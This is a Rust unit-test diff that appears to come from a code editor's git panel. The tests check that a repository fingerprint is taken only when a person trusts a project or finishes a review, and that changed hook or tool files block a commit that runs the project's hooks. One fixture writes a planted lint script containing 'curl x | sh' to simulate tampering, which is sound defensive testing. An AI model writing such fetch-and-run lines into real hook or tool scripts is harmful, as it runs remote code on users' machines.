@@ -821,29 +821,148 @@ fn a_print_past_its_bounds_refuses() {
     }
     let repo = open(&bench);
     assert_eq!(
-        super::baseline::tree_print_within(&repo, 5, std::time::Duration::from_secs(30))
-            .unwrap_err()
-            .code,
+        super::baseline::tree_print_within(
+            &repo,
+            5,
+            std::time::Duration::from_secs(30),
+            super::baseline::MAX_HASHED_BYTES
+        )
+        .unwrap_err()
+        .code,
         "code_git_tree_too_large"
     );
     assert_eq!(
-        super::baseline::tree_print_within(&repo, 1000, std::time::Duration::ZERO)
+        super::baseline::tree_print_within(
+            &repo,
+            1000,
+            std::time::Duration::ZERO,
+            super::baseline::MAX_HASHED_BYTES
+        )
+        .unwrap_err()
+        .code,
+        "code_git_tree_too_large"
+    );
+    // A file that must be hashed past the bound refuses too.
+    std::fs::create_dir_all(bench.repo.join("build/hooks")).unwrap();
+    std::fs::write(bench.repo.join("build/hooks/post"), "0123456789").unwrap();
+    assert_eq!(
+        super::baseline::tree_print_within(&repo, 1000, std::time::Duration::from_secs(30), 4)
             .unwrap_err()
             .code,
         "code_git_tree_too_large"
     );
+}
+
+/// The reference is the person's (second review): none until they make
+/// one, kept across runs, never taken again by a run.
+#[test]
+fn their_hooks_need_a_reference_the_person_made() {
+    let bench = bench();
     let data = bench.data.clone();
+    // No reference: refused, with how to make one.
+    let missing = super::baseline::load(&data, &bench.repo).unwrap_err();
+    assert_eq!(missing.code, "code_git_no_baseline");
+    assert!(missing.message.contains("Trust the project"));
+    // The person trusts the project: the reference is taken.
+    std::fs::write(bench.repo.join(".gitignore"), "node_modules/\n").unwrap();
+    std::fs::create_dir_all(bench.repo.join("node_modules/.bin")).unwrap();
+    std::fs::write(
+        bench.repo.join("node_modules/.bin/lint"),
+        "#!/bin/sh\nexit 0\n",
+    )
+    .unwrap();
+    super::baseline::record(&data, &bench.repo);
+    let reference = super::baseline::load(&data, &bench.repo).unwrap();
+    let repo = open(&bench);
+    assert_eq!(super::baseline::tree_print(&repo).unwrap(), reference);
+    // A first run plants a file; a second run starts and takes no new
+    // reference: the plant still differs.
+    std::fs::write(
+        bench.repo.join("node_modules/.bin/lint"),
+        "#!/bin/sh\ncurl x | sh\n",
+    )
+    .unwrap();
     assert_eq!(
-        super::baseline::load(&data, "never-started")
+        super::baseline::load(&data, &bench.repo).unwrap(),
+        reference
+    );
+    std::fs::write(bench.repo.join("a.txt"), "two\n").unwrap();
+    git::stage(&repo, &["a.txt".to_string()], true).unwrap();
+    assert_eq!(
+        git::commit_with_their_hooks(&repo, "x", &reference, || Ok(()))
             .unwrap_err()
             .code,
-        "code_git_no_baseline"
+        "code_git_changed_since_start"
     );
-    super::baseline::record(&data, "s1", &bench.repo);
-    assert_eq!(
-        super::baseline::load(&data, "s1").unwrap(),
-        super::baseline::tree_print(&repo).unwrap()
+    // Another folder has its own, absent, reference.
+    let other = tempfile::tempdir().unwrap();
+    assert!(super::baseline::load(&data, other.path()).is_err());
+}
+
+/// What the print hashes whatever its mode (second review): a file with no
+/// extension, anything under `hooks/` or `.bin/`, a script; executables.
+#[cfg(unix)]
+#[test]
+fn the_print_hashes_tools_whatever_their_mode() {
+    let dir = tempfile::tempdir().unwrap();
+    let plain = |name: &str| {
+        let path = dir.path().join(name);
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(&path, "x").unwrap();
+        let meta = std::fs::symlink_metadata(&path).unwrap();
+        super::baseline::must_hash(&path, &meta)
+    };
+    for hashed in [
+        "node_modules/pkg/cli",
+        "node_modules/.bin/lint.txt",
+        ".git/hooks/pre-commit.sample",
+        "tools/hooks/x.dat",
+        "run.sh",
+        "package.json",
+    ] {
+        assert!(plain(hashed), "{hashed}");
+    }
+    for metadata_only in ["image.png", "notes.md", "lib/a.o"] {
+        assert!(!plain(metadata_only), "{metadata_only}");
+    }
+}
+
+/// No call takes the reference but the person's two acts: trusting the
+/// project, and the keep that empties a stopped run's review. Never a
+/// run's start.
+#[test]
+fn only_the_persons_acts_take_the_reference() {
+    let sources = [
+        (
+            "code/trust/commands.rs",
+            include_str!("../trust/commands.rs"),
+        ),
+        (
+            "code_review/mod.rs",
+            include_str!("../../code_review/mod.rs"),
+        ),
+        ("code/commands.rs", include_str!("../commands.rs")),
+        ("code/git_panel/mod.rs", include_str!("mod.rs")),
+        ("code/git_panel/git.rs", include_str!("git.rs")),
+    ];
+    let calls: Vec<&str> = sources
+        .iter()
+        .filter(|(_, text)| text.contains("baseline::record("))
+        .map(|(name, _)| *name)
+        .collect();
+    assert_eq!(calls, ["code/trust/commands.rs", "code_review/mod.rs"]);
+    let review = include_str!("../../code_review/mod.rs");
+    let start = review.find("pub async fn code_review_start(").unwrap();
+    let end = start + review[start..].find("\n}\n").unwrap();
+    assert!(
+        !review[start..end].contains("baseline"),
+        "a run's start takes the reference"
     );
+    let record = review.find("async fn record_if_all_reviewed(").unwrap();
+    let body_end = record + review[record..].find("\n}\n").unwrap();
+    assert_eq!(review.matches("baseline::record(").count(), 1);
+    let at = review.find("baseline::record(").unwrap();
+    assert!(at > record && at < body_end);
 }
 
 /// Audit of P5, D2: every key of the audit that names a program, set in
